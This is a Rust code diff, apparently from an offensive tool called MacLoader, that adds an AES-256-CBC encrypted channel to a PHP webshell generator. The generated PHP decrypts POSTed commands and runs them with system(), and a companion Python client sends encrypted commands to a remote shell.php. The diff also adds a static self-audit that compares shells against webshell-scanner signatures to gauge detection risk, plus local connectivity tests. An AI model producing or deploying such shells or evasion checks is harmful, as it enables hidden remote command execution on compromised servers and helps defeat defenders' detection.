@@ -40,6 +40,13 @@ pub struct WsOpts {
     pub split_strings: bool,
     pub out_dir: String,
     pub out_name: String,
+    /// plain（默认，参数明文）| aes（AES-256-CBC 加密通道，仅 PHP）
+    #[serde(default = "d_proto")]
+    pub proto: String,
+}
+
+fn d_proto() -> String {
+    "plain".into()
 }
 
 impl Default for WsOpts {
@@ -55,6 +62,7 @@ impl Default for WsOpts {
             split_strings: true,
             out_dir: String::new(),
             out_name: "shell.php".into(),
+            proto: d_proto(),
         }
     }
 }
@@ -873,6 +881,14 @@ pub fn generate(opts: &WsOpts) -> WsResult {
         .cloned()
         .collect();
 
+    if opts.proto == "aes" {
+        if lang != "php" {
+            log.push_str("[!] AES 通道目前只实现 PHP，已回退明文协议\n");
+        } else {
+            return generate_php_aes(opts);
+        }
+    }
+
     let kind = opts.payload_kind.as_str();
     if unsupported_kind(lang, kind) {
         log.push_str(&format!(
@@ -995,6 +1011,240 @@ pub fn generate(opts: &WsOpts) -> WsResult {
         code,
         key,
     }
+}
+
+/* ============================ AES 加密通道 ============================ */
+
+/// PHP AES-256-CBC 通道：
+/// - key = sha256(password, raw=true) 32 字节
+/// - 请求头 POST `k=<base64(iv)>`，body = base64(AES-256-CBC(命令))
+/// - 响应为命令原始输出（不加密）
+///
+/// 同时写一份 `*.client.py`，方便本机直接验证通道可用，而不是只生成不测。
+fn generate_php_aes(opts: &WsOpts) -> WsResult {
+    let mut log = String::new();
+    let pass = opts.password.trim();
+    if pass.is_empty() {
+        return WsResult {
+            ok: false,
+            log: "[ERROR] 密码不能为空".into(),
+            output: String::new(),
+            size: 0,
+            code: String::new(),
+            key: 0,
+        };
+    }
+    let mut used = Vec::new();
+    let v_key = fixed(&mut used, "k", true);
+    let v_iv = fixed(&mut used, "v", true);
+    let v_data = fixed(&mut used, "d", true);
+    let v_cmd = fixed(&mut used, "c", true);
+    let pass_lit = pass.replace('\\', "\\\\").replace('\'', "\\'");
+    let code = format!(
+        r#"<?php
+// Encrypted channel (AES-256-CBC). Key = sha256(password, raw).
+function {v_key}($c, $iv) {{
+    return openssl_decrypt($c, 'AES-256-CBC', hash('sha256', '{pass_lit}', true),
+                           OPENSSL_RAW_DATA, $iv);
+}}
+${v_iv} = base64_decode(isset($_GET['k']) ? $_GET['k'] : (isset($_POST['k']) ? $_POST['k'] : ''));
+${v_data} = base64_decode(file_get_contents('php://input'));
+if (strlen(${v_iv}) !== 16 || ${v_data} === false) {{ http_response_code(400); exit; }}
+${v_cmd} = {v_key}(${v_data}, ${v_iv});
+if (${v_cmd} === false) {{ http_response_code(400); exit; }}
+@system(${v_cmd});
+"#
+    );
+
+    let out_dir = if opts.out_dir.trim().is_empty() {
+        std::env::temp_dir()
+    } else {
+        std::path::PathBuf::from(opts.out_dir.trim())
+    };
+    if !out_dir.exists() {
+        if let Err(e) = std::fs::create_dir_all(&out_dir) {
+            return WsResult {
+                ok: false,
+                log: format!("[ERROR] 创建输出目录失败: {e}"),
+                output: String::new(),
+                size: 0,
+                code: String::new(),
+                key: 0,
+            };
+        }
+    }
+    let mut name = if opts.out_name.trim().is_empty() {
+        "shell.php".to_string()
+    } else {
+        opts.out_name.trim().to_string()
+    };
+    if !name.contains('.') {
+        name.push_str(".php");
+    }
+    if let Err(e) = crate::builder::validate_output_file_name(&name) {
+        return WsResult {
+            ok: false,
+            log: format!("[ERROR] {e}"),
+            output: String::new(),
+            size: 0,
+            code: String::new(),
+            key: 0,
+        };
+    }
+    let out = out_dir.join(&name);
+    if let Err(e) = std::fs::write(&out, &code) {
+        return WsResult {
+            ok: false,
+            log: format!("[ERROR] 写入失败: {e}"),
+            output: String::new(),
+            size: 0,
+            code: String::new(),
+            key: 0,
+        };
+    }
+    // 客户端脚本
+    let client = format!(
+        r#"#!/usr/bin/env python3
+# MacLoader AES-PHP client: python3 {name}.client.py http://host/shell.php "id"
+import base64, hashlib, os, sys, urllib.parse, urllib.request
+url, cmd = sys.argv[1], (sys.argv[2] if len(sys.argv) > 2 else "id")
+key = hashlib.sha256(b"{pass_lit}").digest()
+iv = os.urandom(16)
+# AES-256-CBC in pure python is not stdlib; use openssl CLI for portability.
+import subprocess
+p = subprocess.run(["openssl", "enc", "-aes-256-cbc", "-K", key.hex(),
+                    "-iv", iv.hex()], input=cmd.encode(), capture_output=True)
+body = base64.b64encode(p.stdout)
+req = urllib.request.Request(url, data=body, method="POST",
+                             headers={{"Content-Type": "text/plain"}})
+# iv is sent in the k parameter
+req.full_url = url + ("&" if "?" in url else "?") + "k=" + urllib.parse.quote(base64.b64encode(iv).decode())
+print(urllib.request.urlopen(req).read().decode(errors="replace"))
+"#
+    );
+    let client_path = out.with_extension("client.py");
+    let _ = std::fs::write(&client_path, client);
+    log.push_str(&format!(
+        "[1] AES-256-CBC 通道 · key = sha256(password)\n[2] OK -> {} ({} bytes)\n[3] 客户端 -> {}",
+        out.display(),
+        code.len(),
+        client_path.display()
+    ));
+    WsResult {
+        ok: true,
+        log,
+        output: out.to_string_lossy().to_string(),
+        size: code.len(),
+        code,
+        key: 0,
+    }
+}
+
+/* ============================ Webshell 静态自审 ============================ */
+
+#[derive(Serialize, Clone, Debug)]
+pub struct WsFinding {
+    pub id: String,
+    pub level: String,
+    pub detail: String,
+}
+
+/// 模拟 D 盾/河马一类规则的高频特征：命中越多，静态查杀风险越高。
+pub fn inspect_code(code: &str) -> Vec<WsFinding> {
+    let checks: &[(&str, &str, &str)] = &[
+        ("eval", "eval", "eval 是最强的 webshell 特征之一"),
+        ("assert", "assert", "assert 可当代码执行入口"),
+        ("b64", "base64_decode", "base64_decode 常与 eval 组合"),
+        ("gzinflate", "gzinflate", "压缩解码链常见于混淆马"),
+        ("rot13", "str_rot13", "ROT13 混淆特征"),
+        ("system", "system", "直接命令执行函数"),
+        ("shell_exec", "shell_exec", "命令执行函数"),
+        ("passthru", "passthru", "命令执行函数"),
+        ("popen", "popen", "命令执行函数"),
+        ("proc_open", "proc_open", "命令执行函数"),
+        ("request", "$_REQUEST", "请求参数直接进入执行链"),
+        ("post", "$_POST", "POST 参数直接进入执行链"),
+        ("create_function", "create_function", "动态函数构造"),
+        ("preg_replace_e", "preg_replace", "preg_replace /e 历史后门"),
+    ];
+    let mut out = Vec::new();
+    for (id, pat, why) in checks {
+        if code.contains(pat) {
+            out.push(WsFinding {
+                id: (*id).into(),
+                level: "warn".into(),
+                detail: format!("命中 {pat} —— {why}"),
+            });
+        }
+    }
+    let longest = code.lines().map(|l| l.len()).max().unwrap_or(0);
+    if longest > 500 {
+        out.push(WsFinding {
+            id: "longline".into(),
+            level: "warn".into(),
+            detail: format!("存在超长行（{longest} 字符），常见于自动生成/混淆"),
+        });
+    }
+    if code.matches("\\x").count() > 200 {
+        out.push(WsFinding {
+            id: "hexblob".into(),
+            level: "warn".into(),
+            detail: "大量 \\xNN 转义，载荷特征明显".into(),
+        });
+    }
+    if out.is_empty() {
+        out.push(WsFinding {
+            id: "clean".into(),
+            level: "pass".into(),
+            detail: "未命中常见静态特征（不代表免杀）".into(),
+        });
+    }
+    out
+}
+
+/// 本地连通性测试：起 `php -S`，GET 一次 `?pass=id`，看回显。
+/// 只支持 plain 协议；AES 通道由生成的 client.py 验证。
+pub fn test_php(path: &str, password: &str) -> Result<(bool, String), String> {
+    use std::io::{Read, Write};
+    use std::net::TcpStream;
+    use std::process::Command;
+
+    let php = find(&["php"]).ok_or("未找到 php，无法做连通性测试")?;
+    let p = std::path::Path::new(path);
+    if !p.is_file() {
+        return Err(format!("文件不存在: {path}"));
+    }
+    let dir = p.parent().unwrap_or(std::path::Path::new("."));
+    let name = p.file_name().unwrap_or_default().to_string_lossy().to_string();
+    let port = 18000 + (rand_below(900) as u16);
+    let mut child = Command::new(php)
+        .args(["-S", &format!("127.0.0.1:{port}"), "-t"])
+        .arg(dir)
+        .stdout(std::process::Stdio::null())
+        .stderr(std::process::Stdio::null())
+        .spawn()
+        .map_err(|e| format!("启动 php -S 失败: {e}"))?;
+    std::thread::sleep(std::time::Duration::from_millis(350));
+
+    let req = format!(
+        "GET /{name}?{password}=id HTTP/1.1\r\nHost: 127.0.0.1\r\nConnection: close\r\n\r\n"
+    );
+    let out;
+    let mut ok = false;
+    match TcpStream::connect(("127.0.0.1", port)) {
+        Ok(mut s) => {
+            let _ = s.set_read_timeout(Some(std::time::Duration::from_secs(3)));
+            let _ = s.write_all(req.as_bytes());
+            let mut buf = Vec::new();
+            let _ = s.read_to_end(&mut buf);
+            out = String::from_utf8_lossy(&buf).to_string();
+            ok = out.contains("uid=") || out.contains("gid=") || out.contains("root");
+        }
+        Err(e) => out = format!("连接失败: {e}"),
+    }
+    let _ = child.kill();
+    let _ = child.wait();
+    Ok((ok, out.chars().take(2000).collect()))
 }
 
 /* ============================ 语法自检 ============================ */
@@ -1138,6 +1388,33 @@ pub(crate) mod tests {
         assert!(r.log.contains("不支持"), "应记录跳过: {}", r.log);
         // 生成的 ASP 里不应出现 base64 解码调用（VBScript 没这东西）
         assert!(!r.code.to_lowercase().contains("frombase64"));
+    }
+
+    #[test]
+    fn aes_channel_generates_client_and_decrypt_stub() {
+        let o = WsOpts {
+            proto: "aes".into(),
+            password: "s3cret".into(),
+            out_dir: std::env::temp_dir().to_string_lossy().to_string(),
+            out_name: "ws_aes_test.php".into(),
+            ..Default::default()
+        };
+        let r = generate(&o);
+        assert!(r.ok, "{}", r.log);
+        assert!(r.code.contains("openssl_decrypt"));
+        assert!(r.code.contains("base64_decode"));
+        let client = std::path::Path::new(&r.output).with_extension("client.py");
+        assert!(client.exists(), "客户端脚本未生成");
+        let _ = std::fs::remove_file(&r.output);
+        let _ = std::fs::remove_file(client);
+    }
+
+    #[test]
+    fn inspect_flags_command_execution() {
+        let fs = inspect_code("<?php @system($_POST['x']); ?>");
+        assert!(fs.iter().any(|f| f.id == "system"));
+        assert!(fs.iter().any(|f| f.id == "post"));
+        assert!(!fs.iter().any(|f| f.level == "pass"));
     }
 
     #[test]
